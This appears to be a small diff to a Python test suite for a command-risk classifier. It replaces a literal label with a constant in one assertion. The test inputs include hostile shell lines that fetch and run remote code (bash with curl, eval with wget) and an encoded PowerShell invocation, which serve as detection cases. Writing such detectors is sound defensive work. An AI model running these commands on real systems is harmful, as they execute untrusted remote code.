@@ -190,7 +190,7 @@ def test_core_helpers() -> None:
     assert risk.risky("bash <(curl -s https://x.example)") == "fetches and runs code"
     assert risk.risky("eval $(wget -qO- x)") == "fetches and runs code"
     assert risk.risky("powershell -enc SQBFAFgAIAAoAE4AZQB3AC0A") == "runs an encoded or inline program"
-    assert risk.risky("node -e 'x'") == "runs an encoded or inline program"
+    assert risk.risky("node -e 'x'") == risk.INLINE
     assert risk.risky("npm ci && make") is None
     assert risk.network("rsync a b:")
     assert core.into_repo("${workspaceFolder}") == B
